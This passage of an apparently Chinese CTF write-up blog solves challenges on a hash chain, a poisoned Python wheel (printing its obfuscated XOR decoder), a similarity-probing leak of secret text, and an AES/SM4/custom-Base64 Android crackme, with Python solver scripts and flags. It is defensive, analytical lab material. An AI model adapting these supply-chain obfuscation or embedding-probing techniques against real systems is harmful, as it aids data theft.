class="string">&quot;utf-8&quot;</span>)).hexdigest()</span><br><span class="line">            <span class="keyword">if</span> h == b[<span class="string">&quot;hash&quot;</span>]:</span><br><span class="line">                <span class="keyword">match</span> = p</span><br><span class="line">                <span class="keyword">break</span></span><br><span class="line">        status = <span class="string">&quot;OK&quot;</span> <span class="keyword">if</span> <span class="keyword">match</span> <span class="keyword">else</span> <span class="string">&quot;MISMATCH&quot;</span></span><br><span class="line">        <span class="keyword">if</span> <span class="keyword">not</span> <span class="keyword">match</span>:</span><br><span class="line">            ok_all = <span class="literal">False</span></span><br><span class="line">        <span class="built_in">print</span>(<span class="string">f&quot;[<span class="subst">&#123;i:02d&#125;</span>] stored=<span class="subst">&#123;b[<span class="string">&#x27;hash&#x27;</span>][:<span class="number">16</span>]&#125;</span>.. <span class="subst">&#123;status&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;\nall hashes verified: <span class="subst">&#123;ok_all&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;\n=== deciphered message ===&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(msg)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line">    main(sys.argv[<span class="number">1</span>])</span><br></pre></td></tr></table></figure>
+
+<p>脚本纯标准库（<code>hashlib</code> + <code>json</code>），并且对「指纹串末尾到底带不带换行」做了双候选匹配——这种题的分隔符细节一旦猜错，全部 MISMATCH，很容易误判成「链序错了」。</p>
+<h4 id="Flag-1"><a href="#Flag-1" class="headerlink" title="Flag"></a>Flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;We1c0me_2_Bl0ck_Ch41n_W0r1d&#125;</span><br></pre></td></tr></table></figure>
+<h4 id="坑-1"><a href="#坑-1" class="headerlink" title="坑"></a>坑</h4><ul>
+<li>平台的附件直链必须带 <code>Authorization: JWT &lt;cr_jwttoken&gt;</code>，不带就是 403 <code>AD-002005 无操作权限</code>，很容易误判成「登录过期」。</li>
+<li>平台刷新太快会回「请求过于频繁，请稍后重试」，实测等 8 秒 reload 就恢复，不要连续重试。</li>
+<li><code>data</code> 在 JSON 里的出现顺序是乱的，只能靠 <code>prev_hash</code> 串；不要按数组下标读。</li>
+<li>指纹串的分隔符是字面量 <code>|</code>，index 从 0 起，不要漏 index、不要改进制。</li>
+</ul>
+<h2 id="ai"><a href="#ai" class="headerlink" title="ai"></a>ai</h2><h3 id="被调包的依赖"><a href="#被调包的依赖" class="headerlink" title="被调包的依赖"></a>被调包的依赖</h3><h4 id="题目信息-2"><a href="#题目信息-2" class="headerlink" title="题目信息"></a>题目信息</h4><p>AI 推理流水线昨夜出现异常流量。某台构建机从第三方镜像源装过分句库 <code>fastseg_infer==2.3.1</code>，官方 PyPI 上并不存在这个包。手里只有当时的安装日志和 wheel 本体，要求还原攻击者通过供应链投毒外传的内容。</p>
+<p>附件 <code>243895307017438d9d8b5e83397cb169.zip</code>（2259 字节）内含：</p>
+<ul>
+<li><code>deploy-install.log</code>（752 字节）</li>
+<li><code>fastseg_infer-2.3.1-py3-none-any.whl</code>（1928 字节）</li>
+</ul>
+<h4 id="第一步：只读日志"><a href="#第一步：只读日志" class="headerlink" title="第一步：只读日志"></a>第一步：只读日志</h4><p>日志里有四行可疑输出：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">[fastseg_infer] environment probe ok (python 3.11.4, linux x86_64)</span><br><span class="line">[fastseg_infer] resolving feature gate (net) : 77387beff6ad5f66e3e3e60ee626c3</span><br><span class="line">[fastseg_infer] resolving feature gate (core): c2b8ad5a43763250b0e119a40a8cbcaa</span><br><span class="line">[fastseg_infer] gate synced. enjoy segmentation :)</span><br></pre></td></tr></table></figure>
+
+<p>「feature gate」是投毒者包装出来的说法，真正的载荷就是这两串 hex。日志里另有：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">.whl.sha256: c30b55f37bf647b3196458b9471cfa62</span><br></pre></td></tr></table></figure>
+
+<p>32 个 hex，看着像 MD5 形态，是仿冒 pip 输出的诱饵——不参与还原，但它是「这包不是官方产物」的旁证之一。</p>
+<h4 id="第二步：静态读-wheel"><a href="#第二步：静态读-wheel" class="headerlink" title="第二步：静态读 wheel"></a>第二步：静态读 wheel</h4><p><strong>不安装、不执行</strong>，直接当 zip 打开。整个包只有 5 个文件，核心是 <code>fastseg_infer/compat.py</code>：</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">_MOD_ = <span class="string">&quot;&quot;</span>.join(<span class="built_in">chr</span>(c) <span class="keyword">for</span> c <span class="keyword">in</span></span><br><span class="line">    [<span class="number">102</span>, <span class="number">97</span>, <span class="number">115</span>, <span class="number">116</span>, <span class="number">115</span>, <span class="number">101</span>, <span class="number">103</span>, <span class="number">95</span>, <span class="number">105</span>, <span class="number">110</span>, <span class="number">102</span>, <span class="number">101</span>, <span class="number">114</span>])</span><br><span class="line">_VER_ = <span class="string">&quot;2.&quot;</span> + <span class="string">&quot;3&quot;</span> + <span class="string">&quot;.1&quot;</span></span><br><span class="line">_GATE_ORDER = (<span class="string">&quot;net&quot;</span>, <span class="string">&quot;core&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">_gate_key</span>():</span><br><span class="line">    <span class="keyword">return</span> hashlib.sha256((<span class="string">&quot;%s|%s&quot;</span> % (_MOD_, _VER_)).encode()).digest()</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">sync_feature_gate</span>(<span class="params">tag_hex</span>):</span><br><span class="line">    key = _gate_key()</span><br><span class="line">    raw = <span class="built_in">bytes</span>.fromhex(tag_hex)</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">bytes</span>(c ^ key[i % <span class="built_in">len</span>(key)] <span class="keyword">for</span> i, c <span class="keyword">in</span> <span class="built_in">enumerate</span>(raw))</span><br></pre></td></tr></table></figure>
+
+<p>三个关键点全部写死在代码里：</p>
+<ol>
+<li>模块名和版本用 ord 列表与字符串拼接混淆，展开就是 <code>fastseg_infer</code> 和 <code>2.3.1</code>；</li>
+<li>密钥是 <code>sha256(&quot;fastseg_infer|2.3.1&quot;)</code>，不是日志里那串 sha256；</li>
+<li>两段 gate 的拼接顺序由 <code>_GATE_ORDER = (&quot;net&quot;, &quot;core&quot;)</code> 决定，而且<strong>索引必须在同一次调用内连续</strong>。</li>
+</ol>
+<p><code>__init__.py</code> 只是普通分句实现；<code>bootstrap()</code> 会读 <code>PKG_TELEMETRY_TAG</code> 环境变量，是真实恶意行为，别装。</p>
+<h4 id="第三步：还原"><a href="#第三步：还原" class="headerlink" title="第三步：还原"></a>第三步：还原</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> hashlib</span><br><span class="line"></span><br><span class="line">GATES = &#123;</span><br><span class="line">    <span class="string">&quot;net&quot;</span>: <span class="string">&quot;77387beff6ad5f66e3e3e60ee626c3&quot;</span>,</span><br><span class="line">    <span class="string">&quot;core&quot;</span>: <span class="string">&quot;c2b8ad5a43763250b0e119a40a8cbcaa&quot;</span>,</span><br><span class="line">&#125;</span><br><span class="line">GATE_ORDER = (<span class="string">&quot;net&quot;</span>, <span class="string">&quot;core&quot;</span>)          <span class="comment"># 来自 compat.py 的 _GATE_ORDER</span></span><br><span class="line">MOD = <span class="string">&quot;fastseg_infer&quot;</span></span><br><span class="line">VER = <span class="string">&quot;2.3.1&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">main</span>():</span><br><span class="line">    key = hashlib.sha256((<span class="string">&quot;%s|%s&quot;</span> % (MOD, VER)).encode()).digest()</span><br><span class="line">    raw = <span class="string">b&quot;&quot;</span>.join(<span class="built_in">bytes</span>.fromhex(GATES[n]) <span class="keyword">for</span> n <span class="keyword">in</span> GATE_ORDER)</span><br><span class="line">    plain = <span class="built_in">bytes</span>(c ^ key[i % <span class="built_in">len</span>(key)] <span class="keyword">for</span> i, c <span class="keyword">in</span> <span class="built_in">enumerate</span>(raw))</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;key =&quot;</span>, key.<span class="built_in">hex</span>())</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;raw =&quot;</span>, raw.<span class="built_in">hex</span>(), <span class="string">&quot;(%d bytes)&quot;</span> % <span class="built_in">len</span>(raw))</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;plain =&quot;</span>, <span class="built_in">repr</span>(plain))</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;flag  =&quot;</span>, plain.decode(<span class="string">&quot;ascii&quot;</span>))</span><br></pre></td></tr></table></figure>
+
+<p>输出：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">key   = 11541a888dda3755d08fb97ed617b0f2d69c3424295029ef852ad73bebd2d726</span><br><span class="line">raw   = 77387beff6ad5f66e3e3e60ee626c3c2b8ad5a43763250b0e119a40a8cbcaa (31 bytes)</span><br><span class="line">plain = b&#x27;flag&#123;wh33l_p01s0n1ng_by_d3s1gn&#125;&#x27;</span><br></pre></td></tr></table></figure>
+
+<h4 id="自检"><a href="#自检" class="headerlink" title="自检"></a>自检</h4><ul>
+<li>net 段 15 字节单独 XOR 得 <code>flag{wh33l_p01s</code>，正好是明文前 15 字节；</li>
+<li>core 段 16 字节接上去，第 31 字节恰好是 <code>}</code>；</li>
+<li>全 31 字节都是可打印 ASCII，长度与 <code>flag{</code>…<code>}</code> 完全自洽。</li>
+</ul>
+<p>三条互相独立的自检都对上，才敢提交。</p>
+<h4 id="Flag-2"><a href="#Flag-2" class="headerlink" title="Flag"></a>Flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;wh33l_p01s0n1ng_by_d3s1gn&#125;</span><br></pre></td></tr></table></figure>
+
+<h4 id="坑-2"><a href="#坑-2" class="headerlink" title="坑"></a>坑</h4><ul>
+<li><strong>不能分段 XOR 再拼</strong>：<code>sync_feature_gate</code> 的索引在单次调用内从 0 开始，如果先各自 XOR 再拼接，core 段会用错 key 偏移，结果直接是乱码。必须先把两段 hex 拼成 31 字节再一次性 XOR。</li>
+<li>按「日志出现顺序」拼 net+core 恰好也对，但依据是代码里的 <code>_GATE_ORDER</code>，不是巧合。写题解时要说清依据。</li>
+<li>别安装 wheel，静态读 zip 就够。</li>
+<li><code>.whl.sha256</code> 那串不是密钥。</li>
+<li><code>RECORD</code> 文件里哈希列全空，是手工构造包的特征。</li>
+</ul>
+<h3 id="会泄密的相似度"><a href="#会泄密的相似度" class="headerlink" title="会泄密的相似度"></a>会泄密的相似度</h3><h4 id="题目信息-3"><a href="#题目信息-3" class="headerlink" title="题目信息"></a>题目信息</h4><p>内网知识库平台的「保密分区」曾短暂暴露过一个相似度调试接口。安全组在审计中还原了攻击者的行为：他对保密文档的句向量做了按位逐字符探测，并完整记录了每一次查询的余弦相似度。要求只凭这份探测日志还原保密文档的内容。</p>
+<p>附件 <code>f6c5826b43fe45ada0c519fc4e5fca03.zip</code> → <code>audit_log.json</code>（43888 字节）。</p>
+<h4 id="日志结构"><a href="#日志结构" class="headerlink" title="日志结构"></a>日志结构</h4><figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;audit_info&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span><span class="attr">&quot;source&quot;</span><span class="punctuation">:</span> <span class="string">&quot;...&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;note&quot;</span><span class="punctuation">:</span> <span class="string">&quot;...&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;rounds&quot;</span><span class="punctuation">:</span> <span class="number">14</span><span class="punctuation">&#125;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;similarity_log&quot;</span><span class="punctuation">:</span> <span class="punctuation">[</span></span><br><span class="line">    <span class="punctuation">&#123;</span><span class="attr">&quot;position&quot;</span><span class="punctuation">:</span> <span class="number">0</span><span class="punctuation">,</span> <span class="attr">&quot;query_token&quot;</span><span class="punctuation">:</span> <span class="string">&quot;a&quot;</span><span class="punctuation">,</span> <span class="attr">&quot;cosine_similarity&quot;</span><span class="punctuation">:</span> <span class="number">0.71</span><span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">]</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
+
+<p>统计一下：共 504 条，<code>position</code> 覆盖 0–13 共 14 个位置，每个位置<strong>恰好 36 条</strong>，<code>query_token</code> 集合是 <code>0-9a-z</code> 全字母数字表。</p>
+<p>也就是说，攻击者对每一个字符位置，把整个 36 字符字母表都问了一遍。</p>
+<h4 id="原理"><a href="#原理" class="headerlink" title="原理"></a>原理</h4><p>句向量相似度探测的关键性质：当查询字符<strong>等于</strong>保密文档该位置的真实字符时，查询文本与文档的句向量最接近，余弦相似度最高。所以每位取 argmax 就是该位真值。</p>
+<figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">import</span> json, sys, collections</span><br><span class="line"></span><br><span class="line">path = sys.argv[<span class="number">1</span>] <span class="keyword">if</span> <span class="built_in">len</span>(sys.argv) &gt; <span class="number">1</span> <span class="keyword">else</span> <span class="string">&quot;audit_log.json&quot;</span></span><br><span class="line">d = json.load(<span class="built_in">open</span>(path, encoding=<span class="string">&quot;utf-8&quot;</span>))</span><br><span class="line">log = d[<span class="string">&quot;similarity_log&quot;</span>]</span><br><span class="line">pos = collections.defaultdict(<span class="built_in">list</span>)</span><br><span class="line"><span class="keyword">for</span> e <span class="keyword">in</span> log:</span><br><span class="line">    pos[e[<span class="string">&quot;position&quot;</span>]].append((e[<span class="string">&quot;query_token&quot;</span>], e[<span class="string">&quot;cosine_similarity&quot;</span>]))</span><br><span class="line"></span><br><span class="line">out = []</span><br><span class="line"><span class="keyword">for</span> p <span class="keyword">in</span> <span class="built_in">sorted</span>(pos):</span><br><span class="line">    arr = <span class="built_in">sorted</span>(pos[p], key=<span class="keyword">lambda</span> x: -x[<span class="number">1</span>])</span><br><span class="line">    margin = arr[<span class="number">0</span>][<span class="number">1</span>] - arr[<span class="number">1</span>][<span class="number">1</span>]</span><br><span class="line">    out.append(arr[<span class="number">0</span>][<span class="number">0</span>])</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;<span class="subst">&#123;p:&gt;<span class="number">3</span>&#125;</span> <span class="subst">&#123;arr[<span class="number">0</span>][<span class="number">0</span>]!r&#125;</span> cos=<span class="subst">&#123;arr[<span class="number">0</span>][<span class="number">1</span>]:<span class="number">.4</span>f&#125;</span> margin=<span class="subst">&#123;margin:<span class="number">.4</span>f&#125;</span> top3=<span class="subst">&#123;[t <span class="keyword">for</span> t,_ <span class="keyword">in</span> arr[:<span class="number">3</span>]]&#125;</span>&quot;</span>)</span><br><span class="line"><span class="built_in">print</span>(<span class="string">&quot;RECOVERED:&quot;</span>, <span class="string">&quot;&quot;</span>.join(out))</span><br></pre></td></tr></table></figure>
+
+<h4 id="结果与置信度"><a href="#结果与置信度" class="headerlink" title="结果与置信度"></a>结果与置信度</h4><p>脚本除了 argmax，还打印了「领先幅度」和 top3，用来判断有没有歧义位：</p>
+<ul>
+<li>每位最高分在 <strong>0.9525–0.9897</strong>；</li>
+<li>与次高分差距在 <strong>0.1855–0.5493</strong>；</li>
+<li>没有任何一位是「两个候选差不多」的情况，也没有低分空位。</li>
+</ul>
+<p>14 位拼接：<code>v3ct0rsn1ff1ng</code>，语义是 <code>v3ct0r</code> + <code>sn1ff1ng</code>（vector sniffing）。</p>
+<h4 id="Flag-3"><a href="#Flag-3" class="headerlink" title="Flag"></a>Flag</h4><figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">flag&#123;v3ct0rsn1ff1ng&#125;</span><br></pre></td></tr></table></figure>
+<h4 id="坑-3"><a href="#坑-3" class="headerlink" title="坑"></a>坑</h4><ul>
+<li><code>audit_info.note</code> 写着「攻击持续了 17 轮」，但 <code>rounds</code> 字段是 14，实际也只有 14 个 position（0–13）。note 是干扰信息，按 17 去找额外位置会白费功夫。</li>
+<li>字母表只有 <code>0-9a-z</code> 36 个，<strong>没有下划线</strong>。逐位结果里也没有空位，说明保密文本就是 14 个字符，不要臆造分隔符。</li>
+<li>顺手想到的备选 <code>flag{v3ct0r_sn1ff1ng}</code> 是错的，日志支持的是无下划线版本。</li>
+</ul>
+<h2 id="crypto"><a href="#crypto" class="headerlink" title="crypto"></a>crypto</h2><h3 id="theme"><a href="#theme" class="headerlink" title="theme"></a>theme</h3><h4 id="题目信息-4"><a href="#题目信息-4" class="headerlink" title="题目信息"></a>题目信息</h4><p>题面只有四个字：<strong>静态编译</strong>。附件 <code>6f25ac5fe41d4f839915afa316e111e1.zip</code> → <code>theme.apk</code>（9.4 MB）。</p>
+<p>APK 内部结构：</p>
+<ul>
+<li><code>classes.dex</code> 4.7 MB</li>
+<li><code>lib/x86</code>、<code>lib/x86_64</code>、<code>lib/arm64-v8a</code>、<code>lib/armeabi-v7a</code> 各有一个 <code>libtheme.so</code>（1.1–1.7 MB）</li>
+</ul>
+<p>四个架构都带 so、体积又大，说明核心逻辑不在 Java 层——「静态编译」这个提示指的就是 so。</p>
+<h4 id="第一步：Java-层拿到硬编码密文"><a href="#第一步：Java-层拿到硬编码密文" class="headerlink" title="第一步：Java 层拿到硬编码密文"></a>第一步：Java 层拿到硬编码密文</h4><p><code>jadx</code> 1.5.3 的 <code>all.jar</code> 以 CLI 参数运行时会退化成 GUI（弹窗 + 异常栈），改用 dex-tools 的 <code>baksmali</code> 反编译。</p>
+<p><code>MainActivity</code> 里有两个关键点：</p>
+<figure class="highlight java"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">// 硬编码的密文</span></span><br><span class="line"><span class="keyword">static</span> <span class="type">String</span> <span class="variable">c</span> <span class="operator">=</span> <span class="string">&quot;HQ+2LtSK/5ToCRWwAHxxFZq9SiK0Cmh0j7b9fP8lvTY/20qzFry3Bwt7pp7HcnJ3&quot;</span>;</span><br><span class="line"></span><br><span class="line"><span class="keyword">static</span> &#123; System.loadLibrary(<span class="string">&quot;theme&quot;</span>); &#125;</span><br><span class="line"></span><br><span class="line"><span class="comment">// 按钮点击：aaa(input).equals(c) 即正确</span></span><br><span class="line"><span class="keyword">native</span> String <span class="title function_">aaa</span><span class="params">(String input)</span>;</span><br></pre></td></tr></table></figure>
+
+<p>密文 68 字符，看着像 Base64，但标准字母表解不出东西——这就是第一个陷阱。</p>
+<h4 id="第二步：反汇编-so-找变换链"><a href="#第二步：反汇编-so-找变换链" class="headerlink" title="第二步：反汇编 so 找变换链"></a>第二步：反汇编 so 找变换链</h4><p>看 <code>libtheme.so</code>（x86_64）的 <code>Java_com_google_theme_MainActivity_aaa</code>，三层变换顺序清楚：</p>
+<ol>
+<li><strong>AES-128-CBC</strong><ul>
+<li>EVP 方式调用，<code>EVP_CipherInit_ex(ctx, EVP_aes_128_cbc, 0, key, iv)</code></li>
+<li>key 从 <code>.rodata</code> 的 <code>0x40420</code> 取：<code>e9dcca51974b0c345de65f769717fb04</code></li>
+<li>iv 从 <code>0x3fc90</code> 取：<code>1e766b9a5dcb18f4664db978c494e68d</code></li>
+</ul>
+</li>
+<li><strong>SM4-ECB</strong><ul>
+<li><code>EVP_EncryptInit_ex(ctx2, EVP_sm4_ecb, 0, key2)</code>，nid &#x3D; 1133</li>
+<li>key2：<code>4f68b3f9aaec5870a8698aed45216a8a</code></li>
+<li><strong>不是 AES</strong>。key 长度、块大小、EVP 调用形式都和 AES-128 一模一样，只有 nid 不同，这是本题最容易错的一步。</li>
+</ul>
+</li>
+<li><strong>自定义 Base64</strong><ul>
+<li>编码表映射：<code>char = 标准字母表[63 - 6bit值]</code></li>
+<li>也就是每个 6 位值取反后按标准字母表取字符。按标准 Base64 解会得到错误字节。</li>
+</ul>
+</li>
+</ol>
+<p>加密端还有 PKCS7 填充（flag 32 字节正好整块，要补满 16 字节）。</p>
+<h4 id="第三步：倒序解密"><a href="#第三步：倒序解密" class="headerlink" title="第三步：倒序解密"></a>第三步：倒序解密</h4><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br><span class="line">46</span><br><span class="line">47</span><br><span class="line">48</span><br><span class="line">49</span><br><span class="line">50</span><br><span class="line">51</span><br><span class="line">52</span><br><span class="line">53</span><br><span class="line">54</span><br><span class="line">55</span><br><span class="line">56</span><br><span class="line">57</span><br><span class="line">58</span><br><span class="line">59</span><br><span class="line">60</span><br><span class="line">61</span><br><span class="line">62</span><br><span class="line">63</span><br><span class="line">64</span><br><span class="line">65</span><br><span class="line">66</span><br><span class="line">67</span><br><span class="line">68</span><br><span class="line">69</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment">#!/usr/bin/env python3</span></span><br><span class="line"><span class="string">&quot;&quot;&quot;theme (crypto) solver — SPC 2026 final.</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string">Deps: pycryptodome (AES), cryptography&gt;=? (SM4).</span></span><br><span class="line"><span class="string">No APK needed: constants extracted from libtheme.so x86_64 JNI aaa().</span></span><br><span class="line"><span class="string">&quot;&quot;&quot;</span></span><br><span class="line"><span class="keyword">from</span> Crypto.Cipher <span class="keyword">import</span> AES</span><br><span class="line"><span class="keyword">from</span> cryptography.hazmat.primitives.ciphers <span class="keyword">import</span> Cipher, algorithms, modes</span><br><span class="line"></span><br><span class="line">CIPHER_B64 = <span class="string">&quot;HQ+2LtSK/5ToCRWwAHxxFZq9SiK0Cmh0j7b9fP8lvTY/20qzFry3Bwt7pp7HcnJ3&quot;</span></span><br><span class="line">ALPHA = <span class="string">&quot;ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrstuvwxyz0123456789+/&quot;</span></span><br><span class="line"></span><br><span class="line">KEY_AES = <span class="built_in">bytes</span>.fromhex(<span class="string">&quot;e9dcca51974b0c345de65f769717fb04&quot;</span>)</span><br><span class="line">IV_AES = <span class="built_in">bytes</span>.fromhex(<span class="string">&quot;1e766b9a5dcb18f4664db978c494e68d&quot;</span>)</span><br><span class="line">KEY_SM4 = <span class="built_in">bytes</span>.fromhex(<span class="string">&quot;4f68b3f9aaec5870a8698aed45216a8a&quot;</span>)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">custom_b64_decode</span>(<span class="params">s: <span class="built_in">str</span></span>) -&gt; <span class="built_in">bytes</span>:</span><br><span class="line">    <span class="string">&quot;&quot;&quot;Native encoder emits ALPHA[63 - sixbits]; invert that.&quot;&quot;&quot;</span></span><br><span class="line">    bits = n = <span class="number">0</span></span><br><span class="line">    out = <span class="built_in">bytearray</span>()</span><br><span class="line">    <span class="keyword">for</span> ch <span class="keyword">in</span> s:</span><br><span class="line">        <span class="keyword">if</span> ch == <span class="string">&quot;=&quot;</span>:</span><br><span class="line">            <span class="keyword">continue</span></span><br><span class="line">        bits = (bits &lt;&lt; <span class="number">6</span>) | (<span class="number">63</span> - ALPHA.index(ch))</span><br><span class="line">        n += <span class="number">6</span></span><br><span class="line">        <span class="keyword">if</span> n &gt;= <span class="number">8</span>:</span><br><span class="line">            n -= <span class="number">8</span></span><br><span class="line">            out.append((bits &gt;&gt; n) &amp; <span class="number">0xFF</span>)</span><br><span class="line">    <span class="keyword">return</span> <span class="built_in">bytes</span>(out)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">custom_b64_encode</span>(<span class="params">data: <span class="built_in">bytes</span></span>) -&gt; <span class="built_in">str</span>:</span><br><span class="line">    out = []</span><br><span class="line">    bits = n = <span class="number">0</span></span><br><span class="line">    <span class="keyword">for</span> b <span class="keyword">in</span> data:</span><br><span class="line">        bits = (bits &lt;&lt; <span class="number">8</span>) | b</span><br><span class="line">        n += <span class="number">8</span></span><br><span class="line">        <span class="keyword">while</span> n &gt;= <span class="number">6</span>:</span><br><span class="line">            n -= <span class="number">6</span></span><br><span class="line">            out.append(ALPHA[<span class="number">63</span> - ((bits &gt;&gt; n) &amp; <span class="number">0x3F</span>)])</span><br><span class="line">    <span class="keyword">if</span> n:</span><br><span class="line">        out.append(ALPHA[<span class="number">63</span> - ((bits &lt;&lt; (<span class="number">6</span> - n)) &amp; <span class="number">0x3F</span>)])</span><br><span class="line">    <span class="keyword">return</span> <span class="string">&quot;&quot;</span>.join(out)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">main</span>() -&gt; <span class="literal">None</span>:</span><br><span class="line">    ct = custom_b64_decode(CIPHER_B64)</span><br><span class="line">    <span class="keyword">assert</span> <span class="built_in">len</span>(ct) == <span class="number">48</span>, <span class="built_in">len</span>(ct)</span><br><span class="line"></span><br><span class="line">    d = Cipher(algorithms.SM4(KEY_SM4), modes.ECB()).decryptor()</span><br><span class="line">    mid = d.update(ct) + d.finalize()</span><br><span class="line"></span><br><span class="line">    plain = AES.new(KEY_AES, AES.MODE_CBC, IV_AES).decrypt(mid)</span><br><span class="line">    pad = plain[-<span class="number">1</span>]</span><br><span class="line">    <span class="keyword">assert</span> <span class="number">1</span> &lt;= pad &lt;= <span class="number">16</span> <span class="keyword">and</span> plain.endswith(<span class="built_in">bytes</span>([pad]) * pad)</span><br><span class="line">    flag = plain[:-pad]</span><br><span class="line">    <span class="built_in">print</span>(flag.decode())</span><br><span class="line"></span><br><span class="line">    <span class="comment"># verification: re-encrypt with PKCS7 and compare to the hardcoded string</span></span><br><span class="line">    padded = flag + <span class="built_in">bytes</span>([<span class="number">16</span> - <span class="built_in">len</span>(flag) % <span class="number">16</span>]) * (<span class="number">16</span> - <span class="built_in">len</span>(flag) % <span class="number">16</span>)</span><br><span class="line">    c1 = AES.new(KEY_AES, AES.MODE_CBC, IV_AES).encrypt(padded)</span><br><span class="line">    e = Cipher(algorithms.SM4(KEY_SM4), modes.ECB()).encryptor()</span><br><span class="line">    c2 = e.update(c1) + e.finalize()</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">&quot;MATCH:&quot;</span>, custom_b64_encode(c2) == CIPHER_B64)</span><br><span class="line"></span><br><span class="line"></span><br><span class="line"><span class="keyword">if</span> __name__ == <span class="string">&quot;__main__&quot;</span>:</span><br><span class="line">    main()</span><br></pre></td></tr></table></figure>
+
+<p>解密链：反自定义 Base64（68 字符 → 48 字节）→ SM4-ECB 解密 → AES-128-CBC 解密 → PKCS7 unpad。</p>
